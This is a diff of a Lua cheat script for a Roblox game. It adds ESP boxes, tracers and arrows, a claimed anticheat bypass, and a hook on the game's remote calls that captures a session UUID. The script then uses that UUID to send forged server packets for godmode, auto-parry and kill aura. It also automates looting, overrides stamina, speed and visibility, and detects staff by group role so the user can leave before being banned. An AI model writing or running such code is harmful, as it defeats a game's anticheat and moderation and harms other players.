+L8:AddToggle("ScrapTracer", { Text = "Tracer", Default = true }):AddColorPicker("ScrapTracerColor", { Default = Color3.fromRGB(0, 255, 0), Title = "Tracer Color" })
+L8:AddToggle("ScrapText", { Text = "Name / Distance", Default = true }):AddColorPicker("ScrapTextColor", { Default = Color3.fromRGB(255, 255, 255), Title = "Text Color" })
+assert(S8:AddToggle("PlayerEspEnabled", { Text = "Enable Player ESP", Default = false, Callback = function(arg1)
+    if arg1 then
+        upv_24:Notify("Player ESP enabled.", 3)
+    else
+        upv_24:Notify("Player ESP disabled.", 3)
+    end
+end }), "Failed to create Player ESP Toggle")
+S8:AddDropdown("PlayerBoxType", { Values = { "2D Box", "3D Box", "Corners", "Highlight" }, Default = "Corners", Multi = false, Text = "Box Type" })
+S8:AddToggle("PlayerBox", { Text = "Display Box", Default = true }):AddColorPicker("PlayerBoxColor", { Default = Color3.fromRGB(0, 0, 255), Title = "ESP Color" })
+S8:AddToggle("PlayerTracer", { Text = "Tracer", Default = true }):AddColorPicker("PlayerTracerColor", { Default = Color3.fromRGB(0, 0, 255), Title = "Tracer Color" })
+S8:AddToggle("PlayerName", { Text = "Name / Distance", Default = true }):AddColorPicker("PlayerNameColor", { Default = Color3.fromRGB(255, 255, 255), Title = "Text Color" })
+M:AddToggle("AutoCollectScrap", { Text = "Auto Collect Scrap", Default = false, Callback = function(arg1)
+    if arg1 then
+        upv_24:Notify("Auto Collect Scrap enabled.", 3)
+    else
+        upv_24:Notify("Auto Collect Scrap disabled.", 3)
+    end
+end })
+local function FQ()
+    local d = {  }
+    for j = 1, 8 do
+        local P = assert(Drawing.new("Line"), "Failed to instantiate Drawing Line for corner brackets")
+        P.Visible = false
+        P.Thickness = 1.5
+        d[j] = P
+    end
+    return d
+end
+local function SQ(arg1)
+    assert(type(arg1) == "table", "Brackets variable parameter must be array")
+    for j = 1, 8 do
+        pcall(function()
+            if arg1[j] then
+                arg1[j]:Remove()
+            end
+        end)
+    end
+end
+local function yQ(arg1)
+    local upv_72 = arg1
+    assert(type(upv_72) == "table", "3D segments list parameter container must be table")
+    for j = 1, #upv_72 do
+        pcall(function()
+            if upv_72[j] then
+                upv_72[j]:Remove()
+            end
+        end)
+    end
+end
+local upv_42 = {  }
+local upv_43 = {  }
+local function wQ(arg1, arg2, arg3, arg4, arg5, arg6, arg7)
+    assert(type(arg1) == "table", "Brackets parameter must be an array")
+    if not arg7 then
+        for j = 1, 8 do
+            if arg1[j] then
+                arg1[j].Visible = false
+            end
+        end
+        return
+    end
+    local I = math.clamp(arg4 * 0.2, 5, 15)
+    assert(arg1[1] and (arg1[2] and (arg1[3] and (arg1[4] and (arg1[5] and (arg1[6] and (arg1[7] and arg1[8])))))), "Malformed brackets structure inside update loop")
+    arg1[1].From = Vector2.new(arg2, arg3)
+    arg1[1].To = Vector2.new(arg2 + I, arg3)
+    arg1[2].From = Vector2.new(arg2, arg3)
+    arg1[2].To = Vector2.new(arg2, arg3 + I)
+    arg1[3].From = Vector2.new(arg2 + arg4, arg3)
+    arg1[3].To = Vector2.new(arg2 + arg4 - I, arg3)
+    arg1[4].From = Vector2.new(arg2 + arg4, arg3)
+    arg1[4].To = Vector2.new(arg2 + arg4, arg3 + I)
+    arg1[5].From = Vector2.new(arg2, arg3 + arg5)
+    arg1[5].To = Vector2.new(arg2 + I, arg3 + arg5)
+    arg1[6].From = Vector2.new(arg2, arg3 + arg5)
+    arg1[6].To = Vector2.new(arg2, arg3 + arg5 - I)
+    arg1[7].From = Vector2.new(arg2 + arg4, arg3 + arg5)
+    arg1[7].To = Vector2.new(arg2 + arg4 - I, arg3 + arg5)
+    arg1[8].From = Vector2.new(arg2 + arg4, arg3 + arg5)
+    arg1[8].To = Vector2.new(arg2 + arg4, arg3 + arg5 - I)
+    for j = 1, 8 do
+        arg1[j].Color = arg6
+        arg1[j].Visible = true
+    end
+end
+local upv_44 = {  }
+local upv_46 = {  }
+local function bQ()
+    local d = {  }
+    for j = 1, 12 do
+        local P = assert(Drawing.new("Line"), "Failed to instantiate 3D segment Drawing Line")
+        P.Visible = false
+        P.Thickness = 1
+        d[j] = P
+    end
+    return d
+end
+local function nQ(arg1, arg2, arg3, arg4, arg5)
+    local upv_74 = arg1
+    assert(type(upv_74) == "string", "Highlight storage unique identifier key must be type string")
+    if not (arg3 or upv_24.Toggles and (upv_24.Toggles.ChamsEnabled and upv_24.Toggles.ChamsEnabled.Value)) or not arg2 then
+        if upv_46[upv_74] then
+            pcall(function()
+                upv_46[upv_74]:Destroy()
+            end)
+            upv_46[upv_74] = nil
+        end
+        return
+    end
+    local upv_75 = upv_46[upv_74]
+    if not upv_75 or upv_75.Parent ~= arg2 then
+        if upv_75 then
+            pcall(function()
+                upv_75:Destroy()
+            end)
+        end
+        upv_75 = Instance.new("Highlight")
+        upv_75.Adornee = arg2
+        upv_75.Parent = arg2
+        upv_46[upv_74] = upv_75
+    end
+    upv_75.FillColor = arg4 or Color3.fromRGB(255, 255, 255)
+    upv_75.OutlineColor = arg5 or Color3.fromRGB(255, 255, 255)
+    upv_75.FillTransparency = 0.5
+    upv_75.OutlineTransparency = 0
+    upv_75.Enabled = true
+end
+local upv_45 = {  }
+local function upv_51(arg1, arg2, targetPos, arg4, arg5)
+    local j, O
+    assert(type(arg1) == "table", "3D Box container lines layer must be table array")
+    local a
+    if not arg5 or (not arg2 or not targetPos) then
+        for j = 1, 12 do
+            if arg1[j] then
+                arg1[j].Visible = false
+            end
+        end
+        return
+    end
+    local w = targetPos.X / 2
+    a = targetPos.Y / 2
+    local i = targetPos.Z / 2
+    local t = { arg2 * CFrame.new(-w, -a, -i), arg2 * CFrame.new(w, -a, -i), arg2 * CFrame.new(w, -a, i), arg2 * CFrame.new(-w, -a, i), arg2 * CFrame.new(-w, a, -i), arg2 * CFrame.new(w, a, -i), arg2 * CFrame.new(w, a, i), arg2 * CFrame.new(-w, a, i) }
+    local Z = { { 1, 2 }, { 2, 3 }, { 3, 4 }, { 4, 1 }, { 5, 6 }, { 6, 7 }, { 7, 8 }, { 8, 5 }, { 1, 5 }, { 2, 6 }, { 3, 7 }, { 4, 8 } }
+    local T = {  }
+    for idx, val in ipairs(t) do
+        O = { upv_41:WorldToViewportPoint(val.Position) }
+        j = O[1]
+        T[idx] = Vector2.new(j.X, j.Y)
+    end
+    for idx, val in ipairs(Z) do
+        j = arg1[idx]
+        local s = T[val[1]]
+        O = j
+        local E = T[val[2]]
+        if j then
+            O = s and E
+        end
+        if O then
+            j.From = s
+            j.To = E
+            j.Color = arg4
+            j.Visible = true
+        end
+    end
+end
+local function upv_54(arg1, arg2, arg3, arg4)
+    local upv_76 = arg1
+    assert(type(upv_76) == "string", "OOB Arrow instance identity token must be type string")
+    if not arg3 or (not (upv_24.Toggles and (upv_24.Toggles.ArrowsEnabled and upv_24.Toggles.ArrowsEnabled.Value)) or not arg2) then
+        if upv_45[upv_76] then
+            pcall(function()
+                upv_45[upv_76]:Remove()
+            end)
+            upv_45[upv_76] = nil
+        end
+        return
+    end
+    local P_1, P_2 = upv_41:WorldToViewportPoint(arg2)
+    if P_2 then
+        if upv_45[upv_76] then
+            upv_45[upv_76].Visible = false
+        end
+        return
+    end
+    local I = upv_45[upv_76]
+    if not I then
+        I = assert(Drawing.new("Triangle"), "Failed to allocate Triangle vector for offscreen arrow")
+        I.Filled = true
+        I.Thickness = 1
+        upv_45[upv_76] = I
+    end
+    local t = Vector2.new(upv_41.ViewportSize.X / 2, upv_41.ViewportSize.Y / 2)
+    local unit = (Vector2.new(P_1.X, P_1.Y) - t).Unit
+    local pointb = t + unit * 150 - unit * 10 + Vector2.new(-unit.Y, unit.X) * 5
+    local pointc = t + unit * 150 - unit * 10 - Vector2.new(-unit.Y, unit.X) * 5
+    I.PointA = t + unit * 150
+    I.PointB = pointb
+    I.PointC = pointc
+    I.Color = arg4 or Color3.fromRGB(255, 255, 255)
+    I.Visible = true
+end
+upv_42.Corners = FQ()
+upv_42.Box2D = assert(Drawing.new("Square"), "Failed to generate square fallback workspace context")
+upv_42.Box2D.Visible = false
+upv_42.Box2D.Filled = false
+upv_42.Box2D.Thickness = 1
+upv_42.Box3D = bQ()
+upv_42.Tracer = assert(Drawing.new("Line"), "Tracer drawing constructor validation failure")
+upv_42.Tracer.Visible = false
+upv_42.Tracer.Thickness = 1
+upv_42.Text = assert(Drawing.new("Text"), "Text formatting space buffer failed initialization allocation")
+upv_42.Text.Visible = false
+upv_42.Text.Size = 13
+upv_42.Text.Center = true
+upv_42.Text.Outline = true
+upv_42.Text.Font = 2
+assert(O:AddLeftGroupbox("settings extra"), "Settings UI elements layout missing construction step"):AddButton("Unload Script", function()
+    upv_24:Unload()
 end)
-coroutine.resume(wrap211)
-local res212 = math.max(0.01, 0.35)
-task.wait(0.35)
-task.spawn(function(...)
-    task.wait(5)
-    task.wait(5) 
+r:LoadAutoloadConfig()
+P:LoadDefault()
+upv_24:Notify("Executing Adonis bypass for chain because the fucking anticheat sucks ass...", 3)
+I()
+local upv_55 = assert(game:GetService("Players"), "Players system reference missing completely from client mapping")
+local dQ = assert(game:GetService("RunService"), "Engine active Core RunService update module tracking loop layer component is null")
+local upv_56 = assert(game:GetService("ReplicatedStorage"), "Shared environment database storage layer ReplicatedStorage instance is missing")
+local upv_58 = assert(upv_55.LocalPlayer, "Local client operational data instance wrapper resolved to a null pointer allocation")
+local function r_1()
+    local tomahawk = upv_56:WaitForChild("GameStuff"):WaitForChild("ItemAnimations"):WaitForChild("Tomahawk")
+    upv_28[1] = tomahawk:WaitForChild("Swing1")
+    upv_28[2] = tomahawk:WaitForChild("Swing2")
+    upv_28[3] = tomahawk:WaitForChild("Swing3")
+end
+local function r_2()
+    return assert(assert(assert(assert(upv_58.Character or upv_58.CharacterAdded:Wait(), "Local execution character missing validation resolution check step"):WaitForChild("CharacterHandler", 9000000000):WaitForChild("Contents", 9000000000), "Character workspace structure handler structure mismatch data stream target state"):WaitForChild("Remotes", 9000000000), "Network communication interface remote channels vector layer folder index map data collection structural location is corrupt"):WaitForChild("Interact", 9000000000), "Transaction protocol entry endpoint remote execution handler reference instance is non-existent")
+end
+local upv_57 = {  }
+local upv_59 = {  }
+pcall(r_1)
+local function onCharacterAdded()
+    do
+        (function()
+        for k, val in pairs(upv_29) do
+            pcall(function()
+                if val then
+                    val:Destroy()
+                end
+            end)
+        end
+        table.clear(upv_29)
+    end)()
+    end
+    local character = upv_58.Character
+    if not character then
+        return
+    end
+    local humanoid = character:FindFirstChildOfClass("Humanoid")
+    local upv_78 = humanoid and humanoid:FindFirstChildOfClass("Animator")
+    if upv_78 then
+        for j = 1, 3 do
+            if upv_28[j] then
+                pcall(function()
+                    upv_29[j] = upv_78:LoadAnimation(upv_28[j])
+                end)
+            end
+        end
+    end
+end
+local currentinteractloopid = os.clock()
+shared.CurrentInteractLoopId = currentinteractloopid
+local upv_64 = nil
+local upv_65 = nil
+upv_65 = hookmetamethod(game, "__namecall", function(...)
+    local c = { select(2, ...) }
+    local a = getnamecallmethod()
+    local d = select(1, ...)
+    local r
+    a = a == "FireServer" and d.Name == "Interact"
+    if a then
+        r = nil
+        if type(c[3]) == "string" and #c[3] == 36 then
+            r = c[3]
+        elseif type(c[4]) == "string" and #c[4] == 36 then
+            r = c[4]
+        end
+        if r and upv_64 ~= r then
+            upv_64 = r
+            task.spawn(function()
+                upv_24:Notify("[DEBUG] captured uuid: " .. upv_64, 6)
+            end)
+        end
+    end
+    return upv_65(d, unpack(c))
 end)
-RunService.Heartbeat:Connect(function(dt) end)
-localPlayer183.CharacterAdded:Connect(function(character)
-    local players219 = game.Players
-    local players220 = game.Players
-    local localPlayer221 = service20.LocalPlayer
-    local players222 = game.Players
-    local localPlayer223 = service20.LocalPlayer
-    local character224 = localPlayer183.Character 
+task.spawn(function()
+    while shared.CurrentInteractLoopId == currentinteractloopid do
+        local d = upv_24.Toggles and upv_24.Toggles.GodmodeToggle
+        if d and d.Value and upv_64 then
+            local r_1, r_2_ = pcall(r_2)
+            if r_1 and r_2_ then
+                pcall(function()
+                    r_2_:FireServer("cxmFHfv,lzzv'f#&*2", nil, upv_64)
+                end)
+            end
+        end
+        task.wait(0.8)
+    end
 end)
-task.spawn(function(...)
+dQ.RenderStepped:Connect(function()
+    local Y, c
+    local d
+    local a = upv_24.Toggles and upv_24.Toggles.FaceChainToggle
+    d = a
+    if d then
+        Y = d.Value
+        c = Y and (upv_58.Character and upv_58.Character:FindFirstChild("HumanoidRootPart"))
+        a = c
+    end
+    if a then
+        c = upv_58.Character.HumanoidRootPart
+        local o = upv_40:FindFirstChild("Misc") and upv_40.Misc:FindFirstChild("AI")
+        Y = o and o:FindFirstChild("CHAIN")
+        a = Y and (Y:FindFirstChild("HumanoidRootPart") or Y:FindFirstChildWhichIsA("BasePart"))
+        if a then
+            c.CFrame = CFrame.lookAt(c.Position, Vector3.new(a.Position.X, c.Position.Y, a.Position.Z))
+        end
+    end
+end)
+task.spawn(function()
+    local Y, c
+    while shared.CurrentInteractLoopId == currentinteractloopid do
+        local a = upv_24.Toggles and upv_24.Toggles.AnimSpeederToggle
+        local d = a
+        if d then
+            Y = d.Value
+            c = Y and upv_58.Character
+            a = c
+        end
+        if a then
+            c = upv_58.Character:FindFirstChildOfClass("Humanoid")
+            if c then
+                local o = c:FindFirstChildOfClass("Animator")
+                Y = upv_24.Options and (upv_24.Options.AnimSpeedValue and upv_24.Options.AnimSpeedValue.Value) or 1
+                if o then
+                    for i, val in ipairs(o:GetPlayingAnimationTracks()) do
+                        val:AdjustSpeed(Y)
+                    end
+                else
+                    for i, val in ipairs(c:GetPlayingAnimationTracks()) do
+                        val:AdjustSpeed(Y)
+                    end
+                end
+            end
+        end
+        task.wait(0.1)
+    end
+end)
+coroutine.wrap(function()
+    local J
+    local upv_81 = ""
+    local tween = 0
+    while shared.CurrentInteractLoopId == currentinteractloopid do
+        local o = upv_24.Toggles and upv_24.Toggles.KillAuraToggle
+        local Y = o and o.Value
+        local r = upv_24.Toggles and upv_24.Toggles.AutoParryToggle
+        local i = r and r.Value
+        local P = upv_24.Toggles and upv_24.Toggles.TomahawkAnimToggle
+        local I = P and P.Value
+        local a = upv_24.Options and upv_24.Options.KillAuraInterval
+        local Z = a and a.Value or 0.35
+        a = upv_24.Options and upv_24.Options.KillAuraRange
+        local A = a and a.Value or 25
+        a = upv_24.Options and upv_24.Options.ChainParryRange
+        local x = a and a.Value or 15
+        a = upv_24.Options and upv_24.Options.ChainParryCooldown
+        local Q = a and a.Value or 10
+        local E = Y
+        local j = math.max(0.01, Z)
+        if not Y then
+            E = i
+        end
+        a = E and upv_64
+        if a then
+            local s = upv_40:FindFirstChild("Misc") and upv_40.Misc:FindFirstChild("AI")
+            a = s and s:FindFirstChild("CHAIN")
+            E = a
+            if E then
+                J = E:FindFirstChild("HumanoidRootPart")
+                a = J or E:FindFirstChildWhichIsA("BasePart")
+            end
+            local O = a
+            a = E and (O and (upv_58.Character and upv_58.Character:FindFirstChild("HumanoidRootPart")))
+            if a then
+                local M = (upv_58.Character.HumanoidRootPart.Position - O.Position).Magnitude
+                local K_1, K_2 = pcall(r_2)
+                J = K_1
+                a = J and K_2
+                if a then
+                    a = i and (M <= x and os.clock() - tween >= Q / 100)
+                    if a then
+                        a = os.clock
+                        local function w8()
+                            K_2:FireServer("ParryBeginT", nil, upv_64)
+                            upv_24:Notify("[DEBUG] parried packet sent successfully", 3)
+                        end
+                        local V = os.clock()
+                        pcall(w8)
+                        tween = V
+                    end
+                    if Y and M <= A then
+                        if I then
+                            task.spawn(function()
+                                if #upv_29 == 0 then
+                                    onCharacterAdded()
+                                end
+                                local tween_2 = upv_29[math.random(1, 3)]
+                                if tween_2 then
+                                    tween_2:Play()
+                                end
+                            end)
+                        end
+                        pcall(function()
+                            local a = upv_81 == { "Swing2" } and { nil } or { "Swing2" }
+                            upv_81 = a
+                            K_2:FireServer("TomahawkSwing", a, upv_64)
+                        end)
+                    end
+                end
+            end
+        end
+        task.wait(j)
+    end
+end)()
+task.spawn(function()
+    local upv_83, I
+    local d = {  }
     while true do
-        task.wait(0.2) 
-    end 
+        local c = upv_24.Toggles and upv_24.Toggles.StaffWatch
+        if c and c.Value then
+            for idx, val in ipairs(upv_55:GetPlayers()) do
+                upv_83 = val
+                I = upv_83 ~= upv_58 and not d[upv_83.UserId]
+                if I then
+                    d[upv_83.UserId] = true
+                    task.spawn(function()
+                        local o = { pcall(function()
+                            return upv_83:GetRoleInGroup(15440770)
+                        end) }
+                        local d = o[2]
+                        if o[1] and d then
+                            local I
+                            o = {  }
+                            local idx = upv_24.Options and upv_24.Options.RolesToDetectDropdown
+                            if idx and idx.Value then
+                                if type(idx.Value) == "table" then
+                                    for key, val in pairs(idx.Value) do
+                                        I = key
+                                        if val then
+                                            table.insert(o, I)
+                                        end
+                                    end
+                                elseif type(idx.Value) == "string" then
+                                    table.insert(o, idx.Value)
+                                end
+                            end
+                            if #o == 0 then
+                                o = upv_25
+                            end
+                            for i, val in ipairs(o) do
+                                if d == val then
+                                    local Z = upv_83.Name .. " of " .. d .. " has joined the game we kicked you to prevent bans."
+                                    local C = upv_24.Options
+                                    local u = C
+                                    if C then
+                                        local j = upv_24.Options.StaffActionDropdown
+                                        C = j
+                                        if j then
+                                            C = upv_24.Options.StaffActionDropdown.Value
+                                            break
+                                        end
+                                        u = C
+                                        break
+                                    end
+                                    local T = u
+                                    if not u then
+                                        T = "Notify"
+                                        break
+                                    end
+                                    if T == "Kick" then
+                                        upv_58:Kick(Z)
+                                        break
+                                    end
+                                    upv_24:Notify(Z, 8)
+                                    break
+                                    break
+                                end
+                            end
+                        end
+                    end)
+                end
+            end
+        end
+        task.wait(5)
+    end
 end)
-local child225 = Workspace:FindFirstChild("Misc")
-local child226 = child225:FindFirstChild("Zones")
-local child227 = child226:FindFirstChild("LootingItems")
-local child228 = child227:FindFirstChild("Scrap")
-local getChildren229 = child228:GetChildren()
-local getPlayers230 = service20:GetPlayers()
-local character231 = Players.OtherPlayer.Character
-local character232 = Players.OtherPlayer.Character
-local child233 = character232:FindFirstChild("HumanoidRootPart")
-local character234 = Players.OtherPlayer.Character
+dQ.Heartbeat:Connect(function()
+    local I, r, t, currentcamera, Z, u, x, A
+    local d = upv_24.Toggles and upv_24.Toggles.infalljustnotammo
+    if d and d.Value and upv_58.Character then
+        local o = upv_58.Character
+        I = o.GetDescendants
+        local Y = o:FindFirstChildOfClass("Humanoid")
+        local w
+        for k, val in pairs(I(o)) do
+            if val:IsA("NumberValue") or val:IsA("IntValue") then
+                w = val.Name
+                u = w
+                Z = w:lower()
+                x = Z:find("stam")
+                A = x or (Z:find("energy") or (Z:find("power") or Z:find("st")))
+                w = u
+                currentcamera = A and (not Z:find("ammo") and not Z:find("max"))
+                if currentcamera then
+                    w = "Value"
+                    val.Value = 100
+                end
+            end
+        end
+        r = Y and Y.WalkSpeed < 16
+        if r then
+            Y.WalkSpeed = 16
+        end
+    end
+    local o = upv_24.Toggles and upv_24.Toggles.RunSpeedToggle
+    local Y
+    if o and (o.Value and (upv_58.Character and not upv_27)) then
+        Y = upv_58.Character:FindFirstChild("RunSpeed", true)
+        r = Y and (Y:IsA("NumberValue") or Y:IsA("IntValue"))
+        if r then
+            if upv_26 == nil then
+                upv_26 = Y.Value
+            end
+            t = upv_24.Options
+            local P = t and (upv_24.Options.RunSpeedValue and upv_24.Options.RunSpeedValue.Value)
+            r = P or 16
+            if Y.Value ~= (P or 16) then
+                upv_27 = true
+                Y.Value = r
+                upv_27 = false
+            end
+        end
+    end
+    Y = upv_24.Toggles and upv_24.Toggles.FullBrightToggle
+    if Y and Y.Value then
+        upv_30.Ambient = Color3.fromRGB(255, 255, 255)
+        upv_30.OutdoorAmbient = Color3.fromRGB(255, 255, 255)
+        upv_30.ClockTime = 14
+        upv_30.Brightness = 2
+    end
+    r = upv_24.Toggles and upv_24.Toggles.NoFogToggle
+    if r and r.Value then
+        upv_30.FogStart = 0
+        upv_30.FogEnd = 9000000000
+        for i, val in ipairs(upv_30:GetChildren()) do
+            if val:IsA("Atmosphere") then
+                upv_38(val)
+                val.Density = 0
+                val.Color = Color3.fromRGB(0, 0, 0)
+                val.Decay = Color3.fromRGB(0, 0, 0)
+                val.Offset = 0
+                val.Haze = 0
+                val.Glare = 0
+            end
+        end
+        I = upv_40.CurrentCamera
+        if I then
+            for i, val in ipairs(I:GetChildren()) do
+                if val:IsA("Atmosphere") then
+                    upv_38(val)
+                    val.Density = 0
+                    val.Color = Color3.fromRGB(0, 0, 0)
+                    val.Decay = Color3.fromRGB(0, 0, 0)
+                    val.Offset = 0
+                    val.Haze = 0
+                    val.Glare = 0
+                end
+            end
+        end
+    end
+    I = upv_24.Toggles and upv_24.Toggles.NoBlurToggle
+    if I and I.Value then
+        for i, val in ipairs(upv_30:GetChildren()) do
+            x = val:IsA("BlurEffect") or val:IsA("DepthOfFieldEffect")
+            if x then
+                val:Destroy()
+            end
+        end
+        t = upv_40.CurrentCamera
+        if t then
+            for i, val in ipairs(t:GetChildren()) do
+                if val:IsA("BlurEffect") or val:IsA("DepthOfFieldEffect") then
+                    val:Destroy()
+                end
+            end
+        end
+    end
+    t = upv_24.Toggles and upv_24.Toggles.UnlockCameraToggle
+    if t and (t.Value and upv_58.Character) then
+        Z = upv_58
+        if upv_58.CameraMaxZoomDistance ~= 9000000000 then
+            Z.CameraMaxZoomDistance = 9000000000
+        end
+        if Z.CameraMinZoomDistance ~= 0 then
+            Z.CameraMinZoomDistance = 0
+        end
+        currentcamera = upv_40.CurrentCamera
+        if currentcamera and currentcamera.CameraType ~= Enum.CameraType.Custom then
+            currentcamera.CameraType = Enum.CameraType.Custom
+        end
+    end
+end)
+upv_58.CharacterAdded:Connect(function()
+    upv_26 = nil
+    table.clear(upv_29)
+end)
+local function upv_66(arg1)
+    if not arg1 or not arg1:FindFirstChild("Prompt") then
+        return false
+    end
+    local c = arg1:FindFirstChild("Gear") or arg1:FindFirstChild("GearMain")
+    if c and (c:IsA("BasePart") or c:IsA("MeshPart")) then
+        return c.Transparency < 1
+    end
+    return false
+end
+task.spawn(function()
+    local Y, c, T, Q, C, w, O, s, j
+    while true do
+        local a = upv_24.Toggles and upv_24.Toggles.AutoCollectScrap
+        local d = a
+        if d then
+            Y = d.Value
+            c = Y and (upv_58.Character and upv_58.Character:FindFirstChild("HumanoidRootPart"))
+            a = c
+        end
+        if a then
+            c = upv_58.Character.HumanoidRootPart
+            local o = upv_40:FindFirstChild("Misc")
+            Y = o and o:FindFirstChild("Zones")
+            local r = Y and Y:FindFirstChild("LootingItems")
+            a = r and r:FindFirstChild("Scrap")
+            if a then
+                local P = nil
+                local I = math.huge
+                local t = nil
+                for i, val in ipairs(a:GetChildren()) do
+                    if val.Name == "ScrapNormal" and upv_66(val) then
+                        w = val:FindFirstChild("Prompt")
+                        C = w
+                        Q = w and C:FindFirstChild("ProximityPrompt")
+                        O = val:IsA("BasePart")
+                        j = O and val or (val.PrimaryPart or val:FindFirstChildWhichIsA("BasePart"))
+                        if Q and j then
+                            s = (c.Position - j.Position).Magnitude
+                            if s < I then
+                                t = Q
+                                P = j
+                                I = s
+                            end
+                        end
+                    end
+                end
+                local Z
+                if P and t then
+                    fireproximityprompt(t, 1)
+                    Z = t.HoldDuration
+                    T = Z and Z > 0
+                    if T then
+                        task.wait(Z)
+                    end
+                end
+            end
+        end
+        task.wait(0.2)
+    end
+end)
+local function upv_67()
+    local T
+    local d = {  }
+    local misc = upv_40:FindFirstChild("Misc")
+    local a
+    local o = misc and misc:FindFirstChild("Zones")
+    local Y = o and o:FindFirstChild("LootingItems")
+    a = Y and Y:FindFirstChild("Scrap")
+    if a then
+        for i, val in ipairs(a:GetChildren()) do
+            if val.Name == "ScrapNormal" and upv_66(val) then
+                T = val:IsA("BasePart") and val or (val.PrimaryPart or val:FindFirstChildWhichIsA("BasePart"))
+                if T then
+                    d[val] = T
+                end
+            end
+        end
+    end
+    local i = {  }
+    upv_57 = d
+    for idx, val in ipairs(upv_55:GetPlayers()) do
+        if val ~= upv_58 and (val.Character and val.Character:FindFirstChild("HumanoidRootPart")) then
+            i[val] = val.Character
+        end
+    end
+    upv_59 = i
+end
+upv_67()
 task.spawn(function()
     while true do
         task.wait(0.1)
-        local child = Workspace:FindFirstChild("Misc")
-        local child_1 = child:FindFirstChild("Zones")
-        local child_2 = child_1:FindFirstChild("LootingItems")
-        local child_3 = child_2:FindFirstChild("Scrap")
-        local getChildren = child_3:GetChildren()
-        local getPlayers = service20:GetPlayers()
-        local character = Players.OtherPlayer.Character
-        local character_1 = Players.OtherPlayer.Character
-        local child_4 = character_1:FindFirstChild("HumanoidRootPart")
-        local character_2 = Players.OtherPlayer.Character 
-    end 
+        upv_67()
+    end
 end)
-RunService.RenderStepped:Connect(function(dt)
-    local character238 = localPlayer183.Character
-    local character239 = localPlayer183.Character
-    local child240 = game.Players.LocalPlayer.Character:FindFirstChild("HumanoidRootPart")
-    local child241 = Workspace:FindFirstChild("Misc")
-    local misc242 = Workspace.Misc
-    local v244 = Workspace.Misc:FindFirstChild("AI")
-    local v246 = v244:FindFirstChild("CHAIN")
-    local res247 = Color3.new()
-    assert(type(res247) == "table")
-    local res248 = Color3.new()
-    assert(type(res248) == "table")
-    assert(type("CHAIN") == "string")
-    local res249 = Color3.new()
-    assert(type(res249) == "table") 
+dQ.RenderStepped:Connect(function()
+    local upv_85, upv_87, T
+    local d
+    local a
+    d = upv_58.Character and upv_58.Character:FindFirstChild("HumanoidRootPart")
+    local c = upv_24.Toggles and upv_24.Toggles.ChainEspEnabled
+    local Y
+    local o = upv_40:FindFirstChild("Misc") and upv_40.Misc:FindFirstChild("AI")
+    Y = o and o:FindFirstChild("CHAIN")
+    if not d or (not (c and c.Value) or not Y) then
+        wQ(upv_42.Corners, 0, 0, 0, 0, Color3.new(), false)
+        upv_42.Box2D.Visible = false
+        upv_51(upv_42.Box3D, nil, nil, Color3.new(), false)
+        nQ("CHAIN", Y, false)
+        upv_54("CHAIN", nil, false, Color3.new())
+        upv_42.Tracer.Visible = false
+        upv_42.Text.Visible = false
+        return
+    end
+    a = Y:FindFirstChild("HumanoidRootPart") or (Y:FindFirstChild("Head") or Y:FindFirstChildWhichIsA("BasePart"))
+    local r = a
+    if not a then
+        wQ(upv_42.Corners, 0, 0, 0, 0, Color3.new(), false)
+        upv_42.Box2D.Visible = false
+        upv_51(upv_42.Box3D, nil, nil, Color3.new(), false)
+        nQ("CHAIN", Y, false)
+        upv_54("CHAIN", nil, false, Color3.new())
+        upv_42.Tracer.Visible = false
+        upv_42.Text.Visible = false
+        return
+    end
+    local magnitude = (d.Position - r.Position).Magnitude
+    local value
+    local P = Color3.fromRGB(255, 0, 0)
+    a = upv_24.Options and upv_24.Options.ChainBoxColor
+    if a then
+        value = a.Value
+        P = value
+    end
+    upv_54("CHAIN", r.Position, true, P)
+    local A_1, A_2 = upv_41:WorldToViewportPoint(r.Position)
+    if not A_2 then
+        wQ(upv_42.Corners, 0, 0, 0, 0, Color3.new(), false)
+        upv_42.Box2D.Visible = false
+        upv_51(upv_42.Box3D, nil, nil, Color3.new(), false)
+        nQ("CHAIN", Y, false)
+        upv_42.Tracer.Visible = false
+        upv_42.Text.Visible = false
+        return
+    end
+    upv_87, upv_85 = Y:GetBoundingBox()
+    local upv_84 = 50
+    local upv_86 = 50
+    pcall(function()
+        local d = upv_41:WorldToViewportPoint((upv_87 * CFrame.new(-upv_85.X / 2, -upv_85.Y / 2, -upv_85.Z / 2)).Position)
+        local c = upv_41:WorldToViewportPoint((upv_87 * CFrame.new(upv_85.X / 2, -upv_85.Y / 2, -upv_85.Z / 2)).Position)
+        local o = upv_41:WorldToViewportPoint((upv_87 * CFrame.new(-upv_85.X / 2, upv_85.Y / 2, -upv_85.Z / 2)).Position)
+        local Y
+        local w = { d, c, o, upv_41:WorldToViewportPoint((upv_87 * CFrame.new(upv_85.X / 2, upv_85.Y / 2, -upv_85.Z / 2)).Position) }
+        c = upv_41.ViewportSize.X
+        o = upv_41.ViewportSize.Y
+        local r = 0
+        Y = 0
+        for i, val in ipairs(w) do
+            c = math.min(c, val.X)
+            o = math.min(o, val.Y)
+            Y = math.max(Y, val.X)
+            r = math.max(r, val.Y)
+        end
+        upv_84 = math.clamp(Y - c, 15, upv_41.ViewportSize.X)
+        upv_86 = math.clamp(r - o, 15, upv_41.ViewportSize.Y)
+    end)
+    if upv_24.Toggles and (upv_24.Toggles.EspDistanceScale and upv_24.Toggles.EspDistanceScale.Value) then
+        T = math.clamp(100 / magnitude, 0.3, 2.5)
+    else
+        T = math.clamp(100 / magnitude, 1, 4)
+    end
+    local E = upv_84 * T
+    local O = upv_86 * T
+    local q = A_1.X - upv_84 * T / 2
+    local M = A_1.Y - upv_86 * T / 2
+    local J = upv_24.Options and (upv_24.Options.ChainBoxType and upv_24.Options.ChainBoxType.Value) or "Corners"
+    local V = upv_24.Toggles and (upv_24.Toggles.ChainBox and upv_24.Toggles.ChainBox.Value)
+    local w8
+    wQ(upv_42.Corners, q, M, E, O, P, V and J == "Corners")
+    if V and J == "2D Box" then
+        upv_42.Box2D.Visible = true
+        upv_42.Box2D.Size = Vector2.new(E, O)
+        upv_42.Box2D.Position = Vector2.new(q, M)
+        upv_42.Box2D.Color = P
+    else
+        upv_42.Box2D.Visible = false
+    end
+    if V and J == "3D Box" then
+        upv_51(upv_42.Box3D, upv_87, upv_85, P, true)
+    else
+        upv_51(upv_42.Box3D, nil, nil, P, false)
+    end
+    nQ("CHAIN", Y, V and J == "Highlight", P, P)
+    if upv_24.Toggles and (upv_24.Toggles.ChainTracer and upv_24.Toggles.ChainTracer.Value) then
